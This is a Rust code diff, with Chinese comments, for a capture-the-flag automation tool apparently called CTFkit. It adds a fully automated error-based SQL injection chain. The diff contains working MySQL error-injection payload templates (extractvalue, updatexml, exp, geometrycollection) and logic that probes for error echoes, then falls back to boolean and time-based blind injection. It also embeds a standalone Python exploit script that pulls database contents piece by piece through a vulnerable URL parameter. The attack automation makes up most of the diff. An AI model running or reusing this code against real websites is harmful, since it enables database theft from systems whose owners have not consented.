@@ -155,7 +155,7 @@ pub struct Session {
     /// 当前待选分支（option id → option），与 ws.decision 同步
     pub pending: BTreeMap<String, BranchOption>,
     pub exp_path: Option<PathBuf>,
-    /// beta2：当前一把梭的链（sqli / sqli_bool / sqli_time / ssti / cmd / lfi / ssrf / xxe / upload / noalnum）
+    /// beta2：当前一把梭的链（sqli / sqli_bool / sqli_time / sqli_err / ssti / cmd / lfi / ssrf / xxe / upload / noalnum）
     pub active_chain: Option<String>,
     /// beta2：已尝试过的分支方案 id（避免反复给同一个方案，2–3 个试完就停）
     pub tried_options: Vec<String>,
@@ -1129,7 +1129,7 @@ impl Session {
             self.web_options = options.cloned().unwrap_or_default();
             return self.oneclick_sqli(url, param, quote, comment);
         }
-        const CHAINS: [&str; 9] = ["sqli_bool", "sqli_time", "ssti", "cmd", "lfi", "ssrf", "xxe", "upload", "noalnum"];
+        const CHAINS: [&str; 10] = ["sqli_bool", "sqli_time", "sqli_err", "ssti", "cmd", "lfi", "ssrf", "xxe", "upload", "noalnum"];
         if !CHAINS.contains(&chain) {
             return SqliOutcome::Failed {
                 message: format!("未知 Web 链：{chain}（可选：sqli / {}）", CHAINS.join(" / ")),
@@ -1164,7 +1164,11 @@ impl Session {
             .and_then(|p| qs.iter().find(|(k, _)| k == p).map(|(_, v)| v.clone()))
             .filter(|v| !v.is_empty())
             .unwrap_or_else(|| "1".into());
-        let quote_val = quote.unwrap_or("'").to_string();
+        let base_is_numeric = !base.is_empty()
+            && base.chars().all(|c| c.is_ascii_digit() || c == '-')
+            && base.chars().any(|c| c.is_ascii_digit());
+        let default_quote = if chain == "sqli_err" && base_is_numeric { "" } else { "'" };
+        let quote_val = quote.unwrap_or(default_quote).to_string();
         let comment_val = comment.filter(|s| !s.is_empty()).unwrap_or("-- -").to_string();
 
         self.ws.plan = None;
@@ -1194,6 +1198,7 @@ impl Session {
         match chain {
             "sqli_bool" => self.stage_bool_compare(true),
             "sqli_time" => self.stage_time_calibrate(true),
+            "sqli_err" => self.stage_err_payload(true),
             _ => self.stage_web_scan(chain, Map::new()),
         }
     }
@@ -1479,6 +1484,187 @@ impl Session {
         self.build_decision("time_no_flag", "time_engine", "时间盲注未命中 flag", reason, options)
     }
 
+    // ---- 报错注入全自动（sqli_err） ----
+
+    /// 归一化 err_payload 产出的函数 tag（如 mysql-extractvalue → extractvalue）。
+    fn normalize_err_fact(&mut self) -> String {
+        let raw = self.ws.facts.get("sqli.err_func").unwrap_or("").to_string();
+        if raw.is_empty() {
+            return String::new();
+        }
+        if let Some(short) = normalize_err_func(&raw) {
+            if short != raw {
+                self.ws.facts.set("sqli.err_tag", raw, "err_payload");
+                self.ws.facts.set("sqli.err_func", short, "solver");
+            }
+            short.to_string()
+        } else {
+            self.ws.facts.set("sqli.err_tag", raw, "err_payload");
+            String::new()
+        }
+    }
+
+    pub(crate) fn stage_err_payload(&mut self, allow_retry: bool) -> SqliOutcome {
+        let ov = self.filter_options("err_payload");
+        let rec = match self.run_step("err_payload", ov) {
+            Ok(r) => r,
+            Err(out) => return out,
+        };
+        let hit = rec.facts_written.iter().any(|k| k == "sqli.err_func")
+            || rec
+                .json
+                .as_ref()
+                .and_then(|j| j.get("hits"))
+                .and_then(|v| v.as_array())
+                .map(|a| !a.is_empty())
+                .unwrap_or(false);
+        if hit {
+            self.normalize_err_fact();
+            return self.stage_err_extract();
+        }
+        let quote_now = self.ws.facts.get("target.quote").unwrap_or("'").to_string();
+        if allow_retry && !quote_now.is_empty() {
+            // 数字型注入点：自动清空引号重试一次（无需用户点分支）
+            self.ws.facts.set("target.quote", "", "solver");
+            return self.stage_err_payload(false);
+        }
+        self.decision_err_probe_failed(&rec)
+    }
+
+    pub(crate) fn stage_err_extract(&mut self) -> SqliOutcome {
+        let func = self.normalize_err_fact();
+        let mut ov = self.filter_options("err_extract");
+        if !ov.contains_key("what") && !ov.contains_key("sql") {
+            ov.insert("what".into(), Value::String("flag".into()));
+        }
+        if !ov.contains_key("func") {
+            let chosen = if func.is_empty() { "auto".to_string() } else { func };
+            ov.insert("func".into(), Value::String(chosen));
+        }
+        if !ov.contains_key("max") {
+            // manifest 契约里 max 默认 20 偏小：长 flag 可能超过 30 字符，这里显式放宽到 600
+            ov.insert("max".into(), Value::String("600".into()));
+        }
+        let rec = match self.run_step("err_extract", ov.clone()) {
+            Ok(r) => r,
+            Err(out) => return out,
+        };
+        if let Some(flag) = rec.flag.clone() {
+            return self.finish_flag(
+                &flag,
+                "报错注入已自动分段取出 flag，可导出 exp.py / writeup.md / 做题包 zip".into(),
+            );
+        }
+        // 指定函数取不到时，用 auto 兜底试一轮（最多一次）
+        let cur_func = ov.get("func").and_then(|v| v.as_str()).unwrap_or("auto").to_string();
+        if cur_func != "auto" {
+            let mut ov_auto = ov.clone();
+            ov_auto.insert("func".into(), Value::String("auto".into()));
+            let rec_auto = match self.run_step("err_extract", ov_auto) {
+                Ok(r) => r,
+                Err(out) => return out,
+            };
+            if let Some(flag) = rec_auto.flag.clone() {
+                return self.finish_flag(
+                    &flag,
+                    "报错注入（自动切换报错函数）已取出 flag，可导出 exp.py / writeup.md / 做题包 zip".into(),
+                );
+            }
+        }
+        self.decision_err_no_flag(&format!(
+            "err_extract 未取到 flag（状态 {}）：可能子查询表/列不对或报错回显被过滤",
+            rec.status
+        ))
+    }
+
+    pub(crate) fn decision_err_probe_failed(&mut self, rec: &RunRecord) -> SqliOutcome {
+        let reason = format!(
+            "err_payload 没发现可用报错回显（状态 {}）：若不返回 SQL 报错、被模板吞掉或引号不匹配，可清空引号重试或改走盲注",
+            rec.status
+        );
+        let quote_now = self.ws.facts.get("target.quote").unwrap_or("").to_string();
+        let mut cands = Vec::new();
+        if !quote_now.is_empty() {
+            cands.push(BranchOption {
+                id: "numeric-quote".into(),
+                label: "数字型重试（quote 置空）".into(),
+                detail: "清空闭合引号重新跑 err_payload 探测".into(),
+                action: BranchAction {
+                    tool: Some("err_payload".into()),
+                    overrides: BTreeMap::from([("quote".to_string(), Value::String("".into()))]),
+                    note: None,
+                },
+            });
+        }
+        cands.push(BranchOption {
+            id: "bool-compare".into(),
+            label: "改走布尔盲注".into(),
+            detail: "没有报错回显时，用 bool_compare 找页面真假响应".into(),
+            action: BranchAction { tool: Some("bool_compare".into()), overrides: BTreeMap::new(), note: None },
+        });
+        cands.push(BranchOption {
+            id: "time-calibrate".into(),
+            label: "改走时间盲注".into(),
+            detail: "完全无回显时，用 time_calibrate 校准 sleep 延迟".into(),
+            action: BranchAction { tool: Some("time_calibrate".into()), overrides: BTreeMap::new(), note: None },
+        });
+        let options = self.filter_tried(cands);
+        if options.len() < 2 {
+            return SqliOutcome::Done { message: format!("{reason}；预设分支已尝试完，可手动调整参数或换链") };
+        }
+        self.build_decision("err_probe_failed", "err_payload", "报错注入探测失败", &reason, options)
+    }
+
+    pub(crate) fn decision_err_no_flag(&mut self, reason: &str) -> SqliOutcome {
+        let quote_now = self.ws.facts.get("target.quote").unwrap_or("").to_string();
+        let mut cands = Vec::new();
+        if !quote_now.is_empty() {
+            cands.push(BranchOption {
+                id: "numeric-quote".into(),
+                label: "数字型重试（quote 置空）".into(),
+                detail: "清空引号重新探测报错函数并取 flag".into(),
+                action: BranchAction {
+                    tool: Some("err_payload".into()),
+                    overrides: BTreeMap::from([("quote".to_string(), Value::String("".into()))]),
+                    note: None,
+                },
+            });
+        }
+        cands.push(BranchOption {
+            id: "bool-compare".into(),
+            label: "改走布尔盲注".into(),
+            detail: "bool_compare 找页面真假响应后自动逐位取 flag".into(),
+            action: BranchAction { tool: Some("bool_compare".into()), overrides: BTreeMap::new(), note: None },
+        });
+        cands.push(BranchOption {
+            id: "time-calibrate".into(),
+            label: "改走时间盲注".into(),
+            detail: "time_calibrate 校准 sleep 延迟后逐位取 flag".into(),
+            action: BranchAction { tool: Some("time_calibrate".into()), overrides: BTreeMap::new(), note: None },
+        });
+        cands.push(BranchOption {
+            id: "err-extract-flag".into(),
+            label: "自动换报错函数再取一次".into(),
+            detail: "用 auto 模式重新跑 err_extract --what flag".into(),
+            action: BranchAction {
+                tool: Some("err_extract".into()),
+                overrides: BTreeMap::from([
+                    ("what".to_string(), Value::String("flag".into())),
+                    ("func".to_string(), Value::String("auto".into())),
+                ]),
+                note: None,
+            },
+        });
+        let mut options = self.filter_tried(cands);
+        if options.len() > 3 {
+            options.truncate(3);
+        }
+        if options.len() < 2 {
+            return SqliOutcome::Done { message: format!("{reason}；预设分支已尝试完，可手动调整参数") };
+        }
+        self.build_decision("err_no_flag", "err_extract", "报错注入未命中 flag", reason, options)
+    }
+
     // ---- 扫描 → 利用 固定链（SSTI / cmd / LFI / SSRF / XXE / upload / noalnum） ----
 
     pub(crate) fn stage_web_scan(&mut self, chain: &str, extra: Map<String, Value>) -> SqliOutcome {
@@ -1612,7 +1798,41 @@ impl Session {
         if chain == "sqli_bool" || chain == "sqli_time" {
             return self.continue_blind_branch(chain, tool, rec, option_id, label);
         }
+        if chain == "sqli_err" {
+            return self.continue_err_branch(chain, tool, rec, option_id, label);
+        }
         self.continue_web_branch(chain, tool, rec, option_id, label)
+    }
+
+    fn continue_err_branch(
+        &mut self,
+        chain: &str,
+        tool: &str,
+        rec: &RunRecord,
+        option_id: &str,
+        label: &str,
+    ) -> SqliOutcome {
+        match tool {
+            "err_payload" => {
+                let hit = rec.facts_written.iter().any(|k| k == "sqli.err_func")
+                    || rec
+                        .json
+                        .as_ref()
+                        .and_then(|j| j.get("hits"))
+                        .and_then(|v| v.as_array())
+                        .map(|a| !a.is_empty())
+                        .unwrap_or(false);
+                if hit {
+                    return self.stage_err_extract();
+                }
+                self.decision_err_probe_failed(rec)
+            }
+            "err_extract" => self.decision_err_no_flag(&format!(
+                "方案「{label}」err_extract 未取到 flag（状态 {}）",
+                rec.status
+            )),
+            _ => self.continue_blind_branch(chain, tool, rec, option_id, label),
+        }
     }
 
     fn continue_web_branch(
@@ -1899,7 +2119,7 @@ if __name__ == "__main__":
         Ok(path)
     }
 
-    /// beta2：按当前链自动选择导出方式（SQLi UNION / 布尔盲注 / 时间盲注 / Web 单次或多次请求复现）。
+    /// beta2：按当前链自动选择导出方式（SQLi UNION / 布尔盲注 / 时间盲注 / 报错注入 / Web 单次或多次请求复现）。
     pub fn export_exp(&mut self) -> Result<PathBuf, String> {
         let chain = self.active_chain.clone().unwrap_or_else(|| {
             self.ws
@@ -1911,6 +2131,7 @@ if __name__ == "__main__":
         match chain.as_str() {
             "sqli_bool" => self.export_bool_exp(),
             "sqli_time" => self.export_time_exp(),
+            "sqli_err" => self.export_err_exp(),
             "sqli" => self.export_sqli_exp(),
             _ => self.export_request_exp(&chain),
         }
@@ -2196,6 +2417,131 @@ if __name__ == "__main__":
         self.write_exp_artifact(&out)
     }
 
+    fn export_err_exp(&mut self) -> Result<PathBuf, String> {
+        let f = &self.ws.facts;
+        let url = f.get("target.url").unwrap_or("").to_string();
+        if url.is_empty() {
+            return Err("当前黑板上没有 target.url，无法导出 exp.py".into());
+        }
+        let param = f.get("target.param").unwrap_or("id").to_string();
+        let base = f.get("target.base").unwrap_or("1").to_string();
+        let quote = f.get("target.quote").unwrap_or("").to_string();
+        let comment = f.get("target.comment").unwrap_or("-- -").to_string();
+        let raw_func = f.get("sqli.err_func").unwrap_or("").to_string();
+        let mut func = normalize_err_func(&raw_func).unwrap_or("extractvalue").to_string();
+        let mut sql = "(SELECT flag FROM users LIMIT 1)".to_string();
+        for a in self.ws.actions.iter().rev() {
+            if a.tool == "err_extract" {
+                if let Some(v) = a.resolved_args.get("sql") {
+                    if !v.trim().is_empty() {
+                        sql = v.clone();
+                    }
+                }
+                if let Some(v) = a.resolved_args.get("func") {
+                    if let Some(n) = normalize_err_func(v) {
+                        func = n.to_string();
+                    }
+                }
+                break;
+            }
+        }
+        let tpl = r#"#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""CTFkit 2.0 rc1 导出的报错注入复现脚本（独立运行，只依赖标准库）。"""
+import re
+import sys
+import urllib.parse
+import urllib.request
+
+URL = __URL__
+PARAM = __PARAM__
+BASE = __BASE__
+QUOTE = __QUOTE__
+COMMENT = __COMMENT__
+SQL = __SQL__
+FUNC = __FUNC__
+SLICE = 30
+MAX_CHARS = 600
+FLAG_RE = re.compile(r"(?i)(?:flag|ctf|key|nss|isctf|dasctf|ctfhub|sctf|suctf|n1ctf|lilctf|newstar|buaa|hgame|geek|nctf|sekaictf|buckeye)\{[^}\r\n]{1,200}\}")
+TEMPLATES = {
+    "extractvalue": "extractvalue(1,concat(0x7e,({sub})))",
+    "updatexml": "updatexml(1,concat(0x7e,({sub})),1)",
+    "exp": "exp(~(select * from(select {sub})a))",
+    "geometrycollection": "geometrycollection((select * from(select {sub})a))",
+}
+PICK = re.compile(r"~([^~'<\n]*)")
+
+
+def inject(payload):
+    p = urllib.parse.urlsplit(URL)
+    pairs = urllib.parse.parse_qsl(p.query, keep_blank_values=True)
+    val = (BASE or "1") + QUOTE + " AND " + payload + COMMENT
+    out, hit = [], False
+    for k, v in pairs:
+        if k == PARAM:
+            out.append((k, val)); hit = True
+        else:
+            out.append((k, v))
+    if not hit:
+        out.append((PARAM, val))
+    return urllib.parse.urlunsplit((p.scheme, p.netloc, p.path, urllib.parse.urlencode(out), p.fragment))
+
+
+def fetch_part(pos):
+    sub = "substr(%s,%d,%d)" % (SQL, pos, SLICE)
+    payload = TEMPLATES[FUNC].format(sub=sub)
+    req = urllib.request.Request(inject(payload), headers={"User-Agent": "CTFkit-exp/2.0"})
+    try:
+        with urllib.request.urlopen(req, timeout=15) as r:
+            body = r.read().decode("utf-8", "replace")
+    except Exception:
+        return None
+    m = PICK.search(body)
+    return m.group(1) if m else None
+
+
+def main():
+    sql = SQL if SQL.strip().startswith("(") else "(" + SQL.strip() + ")"
+    parts, pos = [], 0
+    while pos < MAX_CHARS:
+        part = fetch_part(pos + 1)
+        if part is None or not part:
+            break
+        parts.append(part)
+        print("[*] %d: %s" % (pos + 1, part))
+        if len(part) < SLICE:
+            break
+        pos += SLICE
+    out = "".join(parts)
+    if not out:
+        sys.exit("[-] 未取到报错回显：检查 FUNC / QUOTE / SQL / 目标是否仍可访问")
+    print("[*] 结果:", out)
+    m = FLAG_RE.search(out)
+    if m:
+        print("[+] FLAG:", m.group(0))
+    else:
+        print("[-] 结果未匹配 flag 正则")
+
+
+if __name__ == "__main__":
+    main()
+"#;
+        let sql_wrapped = if sql.trim_start().starts_with('(') {
+            sql.clone()
+        } else {
+            format!("({})", sql.trim())
+        };
+        let out = tpl
+            .replace("__URL__", &Self::py_str(&url))
+            .replace("__PARAM__", &Self::py_str(&param))
+            .replace("__BASE__", &Self::py_str(&base))
+            .replace("__QUOTE__", &Self::py_str(&quote))
+            .replace("__COMMENT__", &Self::py_str(&comment))
+            .replace("__SQL__", &Self::py_str(&sql_wrapped))
+            .replace("__FUNC__", &Self::py_str(&func));
+        self.write_exp_artifact(&out)
+    }
+
     fn export_request_exp(&mut self, chain: &str) -> Result<PathBuf, String> {
         // 找最近一次带 steps 的成功动作（优先命中 flag 的）
         let mut steps_json: Option<Value> = None;
@@ -2375,6 +2721,19 @@ fn chain_spec(id: &str) -> ChainSpec {
             id: "ssti", title: "Web", scan: "ssti_scan", exploit: "ssti_exploit",
             defaults: &[], alt: &[], rescan: &[("all-params", "true")],
         })
+}
+
+fn normalize_err_func(tag: &str) -> Option<&'static str> {
+    let t = tag.trim().to_ascii_lowercase();
+    if t.is_empty() || t == "auto" {
+        return None;
+    }
+    for f in ["extractvalue", "updatexml", "exp", "geometrycollection"] {
+        if t == f || t.ends_with(f) || t.contains(f) {
+            return Some(f);
+        }
+    }
+    None
 }
 
 fn pairs_to_overrides(pairs: &[(&str, &str)]) -> Map<String, Value> {
